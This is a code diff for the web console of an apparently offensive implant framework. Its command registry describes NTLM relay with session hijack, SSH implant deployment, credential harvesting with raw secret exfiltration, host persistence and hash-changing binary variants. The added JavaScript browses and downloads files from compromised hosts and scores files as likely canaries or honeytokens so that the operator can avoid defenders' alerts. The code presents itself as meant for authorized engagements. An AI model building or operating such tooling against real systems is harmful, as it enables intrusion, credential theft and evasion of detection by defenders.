+        { name: 'relay', type: 'module', desc: 'In-memory NTLM relay: a rogue capture front-end (HTTP or SMB2 via --proto) terminates a coerced victim NTLM handshake and relays it into an authenticated session against the target; a SOCKS5 hijack proxy then browses the target as the victim. The SMB2 front-end is the vector real coercion produces (unwraps NTLM from SPNEGO). HTTPS-target browsing uses socks --mitm (operator browser TLS terminated with an ephemeral CA the operator imports — local intercept, not a trust bypass). An ldap[s]:// target drives an LDAP relay instead (SASL/GSS-SPNEGO bind as the victim + one-shot RBCD write via --ldap-object/--ldap-rbcd; no interactive hijack). ACTIVE attack — authorized lab/engagement only. Coercion is out of scope; use relayscan + a coercion tool to drive victims. Rest-gaps: EPA defeats HTTP relay by design; SMB2 front-end is SMB 2.0.2-only and needs the detonation lab for Windows interop; cert-pinned/HSTS-preloaded apps refuse the MITM; LDAP relay needs signing/channel-binding NOT enforced and the live-DC write is lab-only.',
+          args: [{ name: 'subcommand', type: 'string', desc: 'capture start/stop | socks start/stop | list | status' },
+                 { name: 'flags', type: 'string', desc: 'capture: --listen host:port --target url [--proto http|smb] [-k] [--ldap-object DN --ldap-rbcd SID]; socks: --listen host:port [--session id] [--mitm]', optional: true }] },
+        { name: 'validate', type: 'module', desc: 'Validate an SSH credential against discovered targets. Read-only reconnaissance — authenticates but runs no payload.',
+          args: [{ name: 'hosts', type: 'string', desc: 'Comma-separated host list, e.g. 10.0.0.5,10.0.0.6' },
+                 { name: 'user', type: 'string', desc: 'SSH username' },
+                 { name: 'secret', type: 'string', desc: 'Password, or key:/path/to/private_key' }] },
+        { name: 'deploy', type: 'module', desc: 'Deploy the rascal to one in-scope host over SSH. Operator-driven with a mandatory default-deny scope= allowlist — no autonomous self-propagation. Only hosts matching scope= may be targeted.',
+          args: [{ name: 'host', type: 'string', desc: 'Target host (must fall within scope=)' },
+                 { name: 'user', type: 'string', desc: 'SSH username' },
+                 { name: 'secret', type: 'string', desc: 'Password, or key:/path/to/private_key' },
+                 { name: 'scope', type: 'string', desc: 'REQUIRED allowlist: scope=<cidr,host,...> e.g. scope=10.0.0.0/24' },
+                 { name: 'dir', type: 'string', desc: 'Remote install directory (dir=<path>)', optional: true }] },
+        { name: 'harvest', type: 'module', desc: 'Collect local credential material from the target peer. Quiet file-core (SSH private keys, shell history, env vars, cloud/CLI config) runs always and is redacted by default. Opt-in loud collectors (browser stores, Windows registry) only locate + raw-store for OFFLINE decryption — no on-host DPAPI/Keychain/libsecret calls. OpSec: browser/registry touch monitored paths; full= attaches raw secret material to the response (higher exposure, larger transfer). Audit logs options/targets only, never harvested material.',
+          args: [{ name: 'full', type: 'flag', desc: 'Attach raw secret material (unredacted) — louder, larger', optional: true },
+                 { name: 'browser', type: 'flag', desc: 'Locate + raw-store browser credential stores for offline decrypt (loud)', optional: true },
+                 { name: 'registry', type: 'flag', desc: 'Windows-only: PuTTY/WinSCP/VNC/autologon secrets from registry (loud)', optional: true }] },
+        { name: 'persist', type: 'module', desc: 'Catalogue-driven host persistence with a real teardown ledger (console-side, through pkg/persist). `install <technique>` resolves a catalogue entry and installs it on the selected peer, recording an auditable ledger row; `remove <entry-id>` (or `remove --all --confirm`) reverts via that same ledger, never a guess at what was installed; `reconfigure <entry-id>` changes a live entry\'s params in place; `discover` sweeps catalogue-known locations on the peer for persistence this ledger does not yet know about; `adopt <locator>` re-runs that same sweep and claims whichever finding\'s locator matches exactly, taking it into the ledger so teardown can reach it — it does NOT touch the host, and an unmatched locator names what the sweep DID find, never "no such locator"; an unknown-third-party finding is refused, never claimed, and a claimed slot artefact is reachable by `remove` afterward but NOT removable by this tool (the original file content was never recorded by discover), stated at the moment of adoption; `ledger [--all]` is the authoritative view of what this console has installed/removed, independent of any peer; `verify-callback <entry-id>` waits for a NEW check-in as proof the mechanism actually works, not just that the artefact round-tripped. `probe/status/apply/revert/verify/probe-locator/scan/facts` remain the unchanged, implant-side verbs. Run `persist` alone for the live catalogue and full verb list.',
+          args: [{ name: 'verb', type: 'enum:install,remove,reconfigure,discover,adopt,ledger,verify-callback,catalogue,probe,status', desc: 'Persistence verb' },
+                 { name: 'args', type: 'string', desc: '<technique>|<entry-id>|<locator> plus --param=value flags — varies per verb; run `persist` for usage', optional: true }] },
+        { name: 'morph', type: 'module', desc: 'Runtime-Morphing. Hot-swap this implant with a fresh, operator-signed rascal variant already staged on the host (upload it first), then re-execute in place with the same PID. The new binary bytes are verified against the baked-in operator Ed25519 key before anything is swapped, and rejected unless they carry a native-executable magic. Use `morph verify` for a dry run (signature + digest, no swap). Sign a variant operator-side with `morph-sign <binary> <key>`; generate distinct-hash variants with `kitgen generate --variants N`. Unix-only (syscall.Exec); on Windows verification works but the in-place swap is a documented rest-gap.',
+          args: [{ name: 'verify', type: 'flag', desc: 'Dry-run: verify signature + report sha256, do not swap', optional: true },
+                 { name: 'path', type: 'string', desc: 'Path to the staged signed variant on the target host' },
+                 { name: 'signature', type: 'string', desc: 'Base64 Ed25519 signature from `morph-sign`' }] },
+    ];
+
+    var openCards = {};
+    var cardZCounter = 500;
+    var dragState = null;
+
+    function escCmd(s) { var d = document.createElement('div'); d.textContent = s; return d.innerHTML; }
+
+    function createCmdCard(cmd, x, y) {
+        if (openCards[cmd.name]) { openCards[cmd.name].style.zIndex = ++cardZCounter; return; }
+        var card = document.createElement('div');
+        card.className = 'cmd-card';
+        card.style.left = x + 'px';
+        card.style.top = y + 'px';
+        card.style.zIndex = ++cardZCounter;
+        var argsHtml = '';
+        if (cmd.args && cmd.args.length > 0) {
+            argsHtml += '<div class="cmd-card-args-header"><span>ARGUMENT</span><span>TYPE</span><span>DESCRIPTION</span></div>';
+            cmd.args.forEach(function(a) {
+                var optTag = a.optional ? '<span class="optional-tag">optional</span>' : '<span class="required-tag">required</span>';
+                argsHtml += '<div class="cmd-card-arg-row"><div class="cmd-card-arg-name">' + escCmd(a.name) + optTag + '</div><div class="cmd-card-arg-type">' + escCmd(a.type) + '</div><div class="cmd-card-arg-desc">' + escCmd(a.desc) + '</div></div>';
+            });
+        }
+        var altHtml = '';
+        if (cmd.alt) {
+            var parts = cmd.alt.split('\n');
+            altHtml = '<div class="cmd-card-alt">' + escCmd(parts[0]) + (parts.length > 1 ? '<code>' + escCmd(parts.slice(1).join('\n')) + '</code>' : '') + '</div>';
+        }
+        card.innerHTML = '<div class="cmd-card-header" onmousedown="startDragCard(event,\'' + cmd.name + '\')"><span class="cmd-card-name">' + escCmd(cmd.name) + '</span><span class="cmd-card-badge ' + cmd.type + '">' + cmd.type.toUpperCase() + '</span><button class="cmd-card-close" onclick="closeCmdCard(\'' + cmd.name + '\')" title="Close">&#x2715;</button></div><div class="cmd-card-body"><div class="cmd-card-desc">' + escCmd(cmd.desc) + '</div>' + altHtml + argsHtml + '</div>';
+        document.getElementById('cmd-cards-layer').appendChild(card);
+        openCards[cmd.name] = card;
+    }
+
+    function closeCmdCard(name) { var c = openCards[name]; if (c) { c.remove(); delete openCards[name]; } }
+
+    function startDragCard(e, name) {
+        if (e.button !== 0) return;
+        var card = openCards[name]; if (!card) return;
+        card.style.zIndex = ++cardZCounter;
+        var rect = card.getBoundingClientRect();
+        dragState = { card: card, offsetX: e.clientX - rect.left, offsetY: e.clientY - rect.top };
+        e.preventDefault();
+    }
+    document.addEventListener('mousemove', function(e) {
+        if (!dragState) return;
+        dragState.card.style.left = Math.max(0, e.clientX - dragState.offsetX) + 'px';
+        dragState.card.style.top = Math.max(0, e.clientY - dragState.offsetY) + 'px';
+    });
+    document.addEventListener('mouseup', function() { dragState = null; });
+
+    function toggleCommandPalette() {
+        var ov = document.getElementById('cmdPaletteOverlay');
+        if (ov.classList.contains('open')) { closeCmdPalette(); } else { openCmdPalette(); }
+    }
+    function openCmdPalette() {
+        var ov = document.getElementById('cmdPaletteOverlay'); ov.classList.add('open');
+        var s = document.getElementById('cmdPaletteSearch'); s.value = ''; s.focus(); renderCmdPalette('');
+    }
+    function closeCmdPalette() { document.getElementById('cmdPaletteOverlay').classList.remove('open'); }
+    function filterCmdPalette(q) { renderCmdPalette(q.toLowerCase().trim()); }
+    function renderCmdPalette(filter) {
+        var list = document.getElementById('cmdPaletteList');
+        var filtered = commandRegistry.filter(function(c) { return !filter || c.name.indexOf(filter) !== -1 || c.desc.toLowerCase().indexOf(filter) !== -1 || c.type.indexOf(filter) !== -1; });
+        if (filtered.length === 0) { list.innerHTML = '<div class="cmd-palette-empty">No matching commands</div>'; return; }
+        list.innerHTML = filtered.map(function(c) {
+            return '<div class="cmd-palette-item" onclick="spawnCardFromPalette(\'' + c.name + '\')"><span class="cmd-palette-item-name">' + escCmd(c.name) + '</span><span class="cmd-palette-item-desc">' + escCmd(c.desc) + '</span><span class="cmd-palette-item-badge cmd-card-badge ' + c.type + '">' + c.type.toUpperCase() + '</span></div>';
+        }).join('');
+    }
+    var nextCardX = 120, nextCardY = 80;
+    function spawnCardFromPalette(name) {
+        closeCmdPalette();
+        var cmd = commandRegistry.find(function(c) { return c.name === name; }); if (!cmd) return;
+        createCmdCard(cmd, nextCardX, nextCardY);
+        nextCardX += 30; nextCardY += 25;
+        if (nextCardX > window.innerWidth - 400) nextCardX = 120;
+        if (nextCardY > window.innerHeight - 200) nextCardY = 80;
+    }
+
+    /* ═══════════════════════════════════════════════════
+       Right-click context menu + file analysis
+       (Info & Honeypot = passive/zero-read; ELF-PE & Hex = bounded peek)
+       ═══════════════════════════════════════════════════ */
+    var ctxTarget = null; // {side, name, isDir}
+
+    function ctxFindEntry(side, name) {
+        var list = (state[side] && state[side].entries) || [];
+        for (var i = 0; i < list.length; i++) { if (list[i].name === name) return list[i]; }
+        return null;
+    }
+
+    function isControllerSide(side) { return state[side] && state[side].peerId === '__controller__'; }
+
+    function showCtxMenu(event, side, name, isDir) {
+        event.preventDefault();
+        event.stopPropagation();
+        ctxTarget = { side: side, name: name, isDir: !!isDir };
+        var menu = document.getElementById('fb-ctx-menu');
+        var passive = '<span class="ctx-tag passive">passive</span>';
+        var read = '<span class="ctx-tag read">reads bytes</span>';
+        var html = '<div class="fb-ctx-title">' + escapeHtml(name) + '</div>';
+        var write = '<span class="ctx-tag write">writes bytes</span>';
+        html += '<div class="fb-ctx-item" onclick="ctxAction(\'newfile\')"><span class="ctx-ic">&#128221;</span> New File here' + (isDir ? '' : '') + write + '</div>';
+        html += '<div class="fb-ctx-sep"></div>';
+        html += '<div class="fb-ctx-item" onclick="ctxAction(\'info\')"><span class="ctx-ic">&#8505;</span> File Info' + passive + '</div>';
+        html += '<div class="fb-ctx-item" onclick="ctxAction(\'honeypot\')"><span class="ctx-ic">&#127855;</span> Honeypot check' + passive + '</div>';
+        if (!isDir) {
+            html += '<div class="fb-ctx-sep"></div>';
+            html += '<div class="fb-ctx-item" onclick="ctxAction(\'view\')"><span class="ctx-ic">&#128196;</span> View content (sticky)' + read + '</div>';
+            html += '<div class="fb-ctx-item" onclick="ctxAction(\'edit\')"><span class="ctx-ic">&#9998;</span> Edit content' + read + write + '</div>';
+            html += '<div class="fb-ctx-item" onclick="ctxAction(\'header\')"><span class="ctx-ic">&#129516;</span> ELF/PE header' + read + '</div>';
+            html += '<div class="fb-ctx-item" onclick="ctxAction(\'hex\')"><span class="ctx-ic">&#128269;</span> Hex view' + read + '</div>';
+        }
+        menu.innerHTML = html;
+        menu.classList.add('open');
+        // Position, keeping the menu inside the viewport.
+        var mw = menu.offsetWidth, mh = menu.offsetHeight;
+        var x = event.clientX, y = event.clientY;
+        if (x + mw > window.innerWidth) x = window.innerWidth - mw - 6;
+        if (y + mh > window.innerHeight) y = window.innerHeight - mh - 6;
+        menu.style.left = Math.max(4, x) + 'px';
+        menu.style.top = Math.max(4, y) + 'px';
+    }
+
+    function hideCtxMenu() {
+        var menu = document.getElementById('fb-ctx-menu');
+        if (menu) menu.classList.remove('open');
+    }
+
+    function ctxAction(action) {
+        hideCtxMenu();
+        if (!ctxTarget) return;
+        var t = ctxTarget;
+        if (action === 'newfile') {
+            // Right-clicking a folder targets inside it; a file targets its own directory.
+            var baseDir = t.isDir ? joinPath(state[t.side].path, t.name) : state[t.side].path;
+            openNewFileModal(t.side, baseDir);
+        }
+        else if (action === 'info') openInfoModal(t.side, t.name);
+        else if (action === 'honeypot') openHoneypotModal(t.side, t.name);
+        else if (action === 'view') openStickyView(t.side, t.name);
+        else if (action === 'edit') openEditModal(t.side, t.name);
+        else if (action === 'header') openPeekAnalysis(t.side, t.name, 'header');
+        else if (action === 'hex') openPeekAnalysis(t.side, t.name, 'hex');
+    }
+
+    document.addEventListener('click', hideCtxMenu);
+    document.addEventListener('scroll', hideCtxMenu, true);
+    document.addEventListener('keydown', function(e) {
+        if (e.key === 'Escape') { hideCtxMenu(); closeFbModal(); }
+    });
+
+    /* ── Modal plumbing ─────────────────────────────────── */
+    function openFbModal(title, bodyHtml) {
+        document.getElementById('fb-modal-title').innerHTML = title;
+        document.getElementById('fb-modal-body').innerHTML = bodyHtml;
+        document.getElementById('fb-modal-overlay').classList.add('open');
+    }
+    function setFbModalBody(bodyHtml) { document.getElementById('fb-modal-body').innerHTML = bodyHtml; }
+    function closeFbModal() { document.getElementById('fb-modal-overlay').classList.remove('open'); }
+
+    /* ── File Info (passive: only listing metadata) ─────── */
+    function openInfoModal(side, name) {
+        var e = ctxFindEntry(side, name);
+        var path = joinPath(state[side].path, name);
+        var perms = (e && e.permissions) || '—';
+        var ft = (e && e.isDir) ? 'directory' : getFileType(name, perms) || 'file';
+        var dot = name.lastIndexOf('.');
+        var ext = (dot > 0) ? name.substring(dot) : '(none)';
+        var rows = [
+            ['Name', escapeHtml(name)],
+            ['Path', escapeHtml(path)],
+            ['Location', escapeHtml((isControllerSide(side) ? 'Controller (operator) 👑' : state[side].peerId))],
+            ['Type', escapeHtml(ft)],
+            ['Extension', escapeHtml(ext)],
+            ['Size', (e && !e.isDir) ? escapeHtml(formatSize(e.size, false)) + ' <span style="color:var(--text-dim)">(' + (e.size||0) + ' bytes)</span>' : '—'],
+            ['Modified', escapeHtml((e && e.modified) || '—')],
+            ['Permissions', formatPerms(perms)]
+        ];
+        var html = '<dl class="fb-kv">';
+        rows.forEach(function(r) { html += '<dt>' + r[0] + '</dt><dd>' + r[1] + '</dd>'; });
+        html += '</dl>';
+        html += '<div style="margin-top:14px;font-size:0.72rem;color:var(--text-muted)">Derived entirely from the directory listing already fetched — no additional read of this file was performed.</div>';
+        openFbModal('&#8505; File Info — ' + escapeHtml(name), html);
+    }
+
+    /* ── Honeypot indicators (passive metadata heuristics) ─ */
+    // Lure-name tokens frequently used by canary/honeyfile products (Thinkst
+    // Canary, honeytokens, staged decoys). Presence is suggestive, not proof.
+    var HP_LURE_TOKENS = [
+        'canary','honey','honeypot','honeytoken','decoy','tripwire','bait',
+        'password','passwd','secret','confidential','credential','cred',
+        'backup','private','id_rsa','id_ed25519','wallet','seed','.kdbx',
+        'donotopen','do_not_open','do-not-open','topsecret','payroll','salaries','w2','1099'
+    ];
+    // Extensions that entice an operator to open/exfil them.
+    var HP_ENTICING_EXT = ['.kdbx','.pfx','.p12','.pem','.key','.xlsx','.docx','.pdf','.zip','.sql','.bak','.rdp','.ovpn'];
+
+    function honeypotAnalyze(side, e, name) {
+        var signals = [];
+        var lower = name.toLowerCase();
+        var path = joinPath(state[side].path, name).toLowerCase();
+
+        var matched = HP_LURE_TOKENS.filter(function(tok) { return lower.indexOf(tok) !== -1; });
+        if (matched.length) signals.push({ w: 25, t: 'Enticing name token(s): ' + matched.join(', ') });
+
+        var pathHits = ['honey','canary','decoy','bait','tripwire'].filter(function(tok) { return path.indexOf(tok) !== -1 && lower.indexOf(tok) === -1; });
+        if (pathHits.length) signals.push({ w: 20, t: 'Bait-like directory in path: ' + pathHits.join(', ') });
+
+        var dot = lower.lastIndexOf('.');
+        var ext = dot > 0 ? lower.substring(dot) : '';
+        var enticing = HP_ENTICING_EXT.indexOf(ext) !== -1;
+
+        if (e && !e.isDir) {
+            if (e.size === 0 && (enticing || matched.length)) signals.push({ w: 20, t: 'Zero-byte file with an enticing name (placeholder bait)' });
+            else if (enticing && e.size > 0 && e.size < 64) signals.push({ w: 15, t: 'Suspiciously tiny (' + e.size + ' B) for a ' + ext + ' file' });
+        }
+
+        // Mass-staged decoys often share an identical creation minute across siblings.
+        if (e && e.modified && state[side].entries) {
+            var same = state[side].entries.filter(function(x) { return x.modified === e.modified; }).length;
+            if (same >= 5) signals.push({ w: 15, t: same + ' siblings share the exact modified time (bulk-staged directory)' });
+        }
+
+        // World-writable + enticing is an odd combination for genuinely sensitive data.
+        if (e && e.permissions && /w.$/.test(e.permissions.slice(-3)) && (enticing || matched.length)) {
+            signals.push({ w: 10, t: 'World-writable permissions on an "important" file' });
+        }
+
+        var score = signals.reduce(function(a, s) { return a + s.w; }, 0);
+        if (score > 100) score = 100;
+
+        // Informational (non-scoring) notes.
+        var notes = [];
+        notes.push('Metadata-only heuristic — no bytes of this file were read.');
+        notes.push('A canary triggers on READ: to confirm you must open it, which is the tripwire. Weigh the intel against the alert.');
+        if (enticing) notes.push('Extension "' + ext + '" is a common exfil lure.');
+
+        var level = score >= 55 ? 'high' : (score >= 25 ? 'med' : 'low');
+        return { score: score, level: level, signals: signals, notes: notes };
+    }
+
+    function openHoneypotModal(side, name) {
+        var e = ctxFindEntry(side, name);
+        var r = honeypotAnalyze(side, e, name);
+        var labels = { low: 'Low suspicion', med: 'Possible honeypot', high: 'Likely honeypot / canary' };
+        var html = '';
+        html += '<div class="hp-verdict ' + r.level + '">';
+        html += '<div class="hp-score">' + r.score + '</div>';
+        html += '<div><div class="hp-label">' + labels[r.level] + '</div><div class="hp-sub">passive indicator score (0–100)</div></div>';
+        html += '</div>';
+
+        html += '<div class="fb-section-title">Signals</div>';
+        if (r.signals.length === 0) {
+            html += '<div class="hp-empty">No passive honeypot indicators from name / size / timing metadata.</div>';
+        } else {
+            html += '<ul class="hp-signals">';
+            r.signals.forEach(function(s) { html += '<li class="hp-signal"><span class="hp-w">+' + s.w + '</span><span class="hp-desc">' + escapeHtml(s.t) + '</span></li>'; });
+            html += '</ul>';
+        }
+
+        html += '<div class="fb-section-title">Notes</div><ul class="hp-signals">';
+        r.notes.forEach(function(n) { html += '<li class="hp-signal"><span class="hp-w info">&#9432;</span><span class="hp-desc">' + escapeHtml(n) + '</span></li>'; });
+        html += '</ul>';
+
+        if (!(e && e.isDir)) {
+            var free = isControllerSide(side);
+            html += '<div class="fb-modal-actions">';
+            html += '<button class="fb-btn ' + (free ? '' : 'warn') + '" onclick="deepCanaryCheck(\'' + side.replace(/'/g,"\\'") + '\', \'' + escapeHtml(name).replace(/'/g,"\\'") + '\')">' +
+                    (free ? 'Deep content check' : '&#9888; Deep content check (reads ~4 KB)') + '</button>';
+            html += '</div>';
+        }
+        openFbModal('&#127855; Honeypot check — ' + escapeHtml(name), html);
+    }
+
+    // Deep check reads a bounded prefix and scans it for canary content markers
+    // (tracking URLs, product strings). This is a READ — gated exactly like the
+    // hex/header peek.
+    function deepCanaryCheck(side, name) {
+        performPeek(side, name, 4096, function(bytes, meta) {
+            var text = '';
+            for (var i = 0; i < bytes.length; i++) { var c = bytes[i]; text += (c >= 32 && c < 127) ? String.fromCharCode(c) : ' '; }
+            var low = text.toLowerCase();
+            var markers = ['canarytokens','canarytoken','thinkst','honeytoken','canary.tools','.canary.','tracking pixel','x-canary'];
+            var hits = markers.filter(function(m) { return low.indexOf(m) !== -1; });
+            // Office/PDF files phoning home often embed remote http(s) refs in the header.
+            var urlHit = /https?:\/\/[a-z0-9.-]+/i.test(text) ? (text.match(/https?:\/\/[a-z0-9.-]+/i)[0]) : null;
+            var html = '<div class="hex-meta">Scanned first ' + bytes.length + ' of ' + meta.size + ' bytes.</div>';
+            if (hits.length) {
+                html += '<div class="hp-verdict high"><div class="hp-score">!</div><div><div class="hp-label">Canary content markers found</div><div class="hp-sub">' + escapeHtml(hits.join(', ')) + '</div></div></div>';
+            } else {
+                html += '<div class="hp-verdict low"><div class="hp-score">✓</div><div><div class="hp-label">No known canary markers in prefix</div><div class="hp-sub">absence is not proof — the trigger may be elsewhere in the file</div></div></div>';
+            }
+            if (urlHit) html += '<div class="fb-warn-box">Embedded URL in prefix: <b>' + escapeHtml(urlHit) + '</b> — verify it is not a beacon/callback.</div>';
+            setFbModalBody(html);
+        });
+    }
+
+    /* ── ELF/PE header + Hex viewer (bounded peek) ──────── */
+    // fbAnalysisTarget holds the file the currently-open analysis modal is about,
+    // so the Read Full / Save buttons drive off state instead of paths embedded in
+    // onclick (escapeHtml does not escape quotes — see [[filebrowser-auth]] notes).
+    var fbAnalysisTarget = null; // {side, name, path, mode}
+
+    function openPeekAnalysis(side, name, mode) {
+        var titleIcon = mode === 'hex' ? '&#128269; Hex view' : '&#129516; ELF/PE header';
+        fbAnalysisTarget = { side: side, name: name, path: joinPath(state[side].path, name), mode: mode };
+        if (isControllerSide(side)) {
+            // Controller = operator's own disk; read freely, no canary risk.
+            openFbModal(titleIcon + ' — ' + escapeHtml(name), '<div class="hex-meta">Reading…</div>');
+            performPeek(side, name, 4096, function(bytes, meta) {
+                setFbModalBody(renderAnalysis(mode, bytes, meta));
+            });
+            return;
+        }
+        // Peer node — reading is the potential tripwire. Gate behind a warning.
+        var warn = '<div class="fb-warn-box"><b>&#9888; This reads bytes from a remote target.</b><br>' +
+            'If this file is a canary / honeyfile, the read itself is the tripwire and may raise an alert on the blue team’s side. ' +
+            '“Read first 4 KB” fetches only a bounded prefix; “Read Full” pulls the <b>entire</b> file — a much louder read.</div>';
+        warn += '<div class="fb-modal-actions"><button class="fb-btn" onclick="closeFbModal()">Cancel</button>' +
+            '<button class="fb-btn warn" onclick="confirmPeek()">Read first 4 KB</button>' +
+            '<button class="fb-btn danger" onclick="confirmPeekFull()">Read Full</button></div>' +
+            '<div class="fb-adult-note">Adult? “Read Full” downloads the whole file — a second, larger read = worse OpSec on a canary.</div>';
+        openFbModal(titleIcon + ' — ' + escapeHtml(name), warn);
+    }
+
+    function confirmPeek() {
+        var t = fbAnalysisTarget; if (!t) return;
+        setFbModalBody('<div class="hex-meta">Reading first 4 KB from target…</div>');
+        performPeek(t.side, t.name, 4096, function(bytes, meta) {
+            setFbModalBody(renderAnalysis(t.mode, bytes, meta));
+        });
+    }
+
+    // confirmPeekFull pulls the ENTIRE file (loud) and renders the analysis over it.
+    // The full bytes are cached, so the Save button then serves them with no re-read.
+    async function confirmPeekFull() {
+        var t = fbAnalysisTarget; if (!t) return;
+        setFbModalBody('<div class="hex-meta">Reading the ENTIRE file from target… (larger read — worse OpSec)</div>');
+        var r = await readFullBytes(t.side, t.path);
+        if (r.error) {
+            setFbModalBody('<div class="fb-warn-box">Full read failed: ' + escapeHtml(r.error) + '</div>');
+            logConsole('Full read failed for ' + t.path + ': ' + r.error, 'warn');
+            return;
+        }
+        cacheStorePath(state[t.side].peerId, t.path, r.bytes, true);
+        logConsole('Full read ' + t.path + ' (' + r.bytes.length + ' B' + (isControllerSide(t.side) ? ', local' : ', remote') + ')');
+        setFbModalBody(renderAnalysis(t.mode, r.bytes, { size: r.bytes.length, eof: true }));
+    }
+
+    // analysisFooterHtml renders the Save control under the header/hex view. When the
+    // cache already holds the whole file the button saves instantly; otherwise it
+    // warns that Save will trigger a full (louder) read first.
+    function analysisFooterHtml(full) {
+        var label = full ? '&#128190; Save file (cached)' : '&#128190; Save full file';
+        var note = full ? '' :
+            '<div class="fb-adult-note">Adult? Only a prefix is cached — Save pulls the rest (full read).</div>';
+        return '<div class="fb-analysis-foot"><button class="fb-btn warn" onclick="saveAnalysis()">' + label + '</button>' + note + '</div>';
+    }
+
+    function renderAnalysis(mode, bytes, meta) {
+        var body = mode === 'hex' ? renderHex(bytes, meta) : renderHeader(bytes, meta);
+        return body + analysisFooterHtml(!!meta.eof);
+    }
+
+    // saveAnalysis downloads the target file. If the full bytes are already cached
+    // (from a Read Full or a small file whose peek covered it) it saves straight from
+    // memory; otherwise it does the full read first, caches, then saves.
+    async function saveAnalysis() {
+        var t = fbAnalysisTarget; if (!t) return;
+        var cached = cacheGet(t.side, t.path);
+        if (cached && cached.full) {
+            downloadBytes(cached.bytes, t.name);
+            logConsole('Saved ' + t.path + ' from cache (' + cached.size + ' B)');
+            return;
+        }
+        logConsole('Reading full ' + t.path + ' for download…');
+        var r = await readFullBytes(t.side, t.path);
+        if (r.error) { logConsole('Save failed for ' + t.path + ': ' + r.error, 'warn'); return; }
+        cacheStorePath(state[t.side].peerId, t.path, r.bytes, true);
+        downloadBytes(r.bytes, t.name);
+        logConsole('Downloaded full ' + t.path + ' (' + r.bytes.length + ' B)');
+    }
+
+    /* ── Byte cache + download ──────────────────────────────
+       Any read (peek prefix, sticky preview, or full download) stashes its
+       bytes here keyed by peer + absolute path. `full:true` means the cached
+       bytes are the ENTIRE file, so a later "Save" can hand them straight to
+       the browser with no second read of the target — which matters on a
+       canary, where every read is a tripwire. */
+    var peekCache = {};                    // key -> {bytes, size, full}
+    var HEX_RENDER_MAX = 32 * 1024;        // cap hex rows we build for a full read
+    function cacheKeyFor(peerId, path) { return (peerId || '__local__') + ' ' + path; }
+    function cacheStorePath(peerId, path, bytes, full) {
+        var k = cacheKeyFor(peerId, path);
+        var prev = peekCache[k];
+        // Never downgrade a full cache entry to a partial one.
+        if (prev && prev.full && !full) return;
+        peekCache[k] = { bytes: bytes, size: bytes.length, full: !!full };
+    }
+    function cacheGet(side, path) { return peekCache[cacheKeyFor(state[side].peerId, path)]; }
+
+    // downloadBytes hands raw bytes to the browser as a file download (client-side,
+    // straight from memory — no extra mesh traffic when the cache is already full).
+    function downloadBytes(bytes, filename) {
+        var blob = new Blob([bytes], { type: 'application/octet-stream' });
+        var url = URL.createObjectURL(blob);
+        var a = document.createElement('a');
+        a.href = url;
+        a.download = filename || 'download.bin';
+        document.body.appendChild(a);
+        a.click();
+        document.body.removeChild(a);
+        setTimeout(function() { URL.revokeObjectURL(url); }, 2000);
+    }
+
+    // readFullBytes pulls the ENTIRE file via /api/download (peer streams it to the
+    // operator daemon FS, then it is served as an attachment). This is the "loud"
+    // read — the whole file, not a bounded prefix. Returns {bytes} or {error}.
+    async function readFullBytes(side, path) {
+        var s = state[side];
+        var url = '/api/download?id=' + encodeURIComponent(s.peerId) +
+                  '&path=' + encodeURIComponent(path);
+        try {
+            var resp = await fetch(url);
+            if (!resp.ok) {
+                var msg = 'download failed (HTTP ' + resp.status + ')';
+                try { var j = JSON.parse(await resp.text()); if (j && j.error) msg = j.error; } catch (e) {}
+                fbHandleAuthError(msg);
+                return { error: msg };
+            }
+            var buf = await resp.arrayBuffer();
+            return { bytes: new Uint8Array(buf) };
+        } catch (err) {
+            return { error: String(err) };
+        }
+    }
+
+    // performPeek fetches /api/peek and hands decoded bytes + meta to cb.
+    // On error it renders the error into the modal body.
+    async function performPeek(side, name, nbytes, cb) {
+        var s = state[side];
+        var path = joinPath(s.path, name);
+        try {
+            var url = '/api/peek?id=' + encodeURIComponent(s.peerId) +
+                      '&path=' + encodeURIComponent(path) + '&bytes=' + nbytes;
+            var resp = await fetch(url);
+            var data = await resp.json();
+            if (data.error) {
+                setFbModalBody('<div class="fb-warn-box">Peek failed: ' + escapeHtml(data.error) + '</div>');
+                logConsole('Peek failed for ' + path + ': ' + data.error, 'warn');
+                fbHandleAuthError(data.error);
+                return;
+            }
+            var bytes = b64ToBytes(data.b64 || '');
+            // Cache what we touched. eof true ⇒ the prefix IS the whole file, so
+            // a later Save needs no second read.
+            cacheStorePath(s.peerId, path, bytes, !!data.eof);
+            logConsole('Peeked ' + bytes.length + ' bytes of ' + path + (isControllerSide(side) ? ' (local)' : ' (remote read)'));
+            cb(bytes, data);
+        } catch (err) {
+            setFbModalBody('<div class="fb-warn-box">Peek error: ' + escapeHtml(String(err)) + '</div>');
+        }
+    }
+
+    function b64ToBytes(b64) {
+        var bin = atob(b64);
+        var out = new Uint8Array(bin.length);
+        for (var i = 0; i < bin.length; i++) out[i] = bin.charCodeAt(i);
+        return out;
+    }
+
+    /* ── Byte reading helpers ───────────────────────────── */
+    function u16(b, off, le) { return le ? (b[off] | (b[off+1] << 8)) : ((b[off] << 8) | b[off+1]); }
+    function u32le(b, off) { return (b[off] | (b[off+1] << 8) | (b[off+2] << 16) | (b[off+3] << 24)) >>> 0; }
+
+    var ELF_MACHINE = { 2:'SPARC', 3:'x86 (i386)', 8:'MIPS', 20:'PowerPC', 21:'PowerPC64', 40:'ARM', 42:'SuperH', 50:'IA-64', 62:'x86-64 (AMD64)', 183:'AArch64 (ARM64)', 243:'RISC-V' };
+    var ELF_TYPE = { 0:'NONE', 1:'REL (object)', 2:'EXEC (executable)', 3:'DYN (shared object / PIE)', 4:'CORE' };
+    var PE_MACHINE = { 0x14c:'x86 (i386)', 0x8664:'x86-64 (AMD64)', 0x1c0:'ARM', 0x1c4:'ARMv7 (Thumb-2)', 0xaa64:'ARM64', 0x200:'IA-64', 0x1f0:'PowerPC', 0x166:'MIPS' };
+
+    // parseBinaryHeader inspects the magic bytes and returns {kind, badge, rows[]}.
+    function parseBinaryHeader(b) {
+        var rows = [];
+        if (b.length >= 20 && b[0] === 0x7f && b[1] === 0x45 && b[2] === 0x4c && b[3] === 0x46) {
+            var cls = b[4] === 2 ? '64-bit' : (b[4] === 1 ? '32-bit' : 'unknown class');
+            var le = b[5] === 1;
+            var endian = le ? 'little-endian' : (b[5] === 2 ? 'big-endian' : 'unknown');
+            var etype = u16(b, 16, le), emach = u16(b, 18, le);
+            rows.push(['Format', 'ELF']);
+            rows.push(['Class', cls]);
+            rows.push(['Endianness', endian]);
+            rows.push(['OS ABI', 'byte 0x' + b[7].toString(16)]);
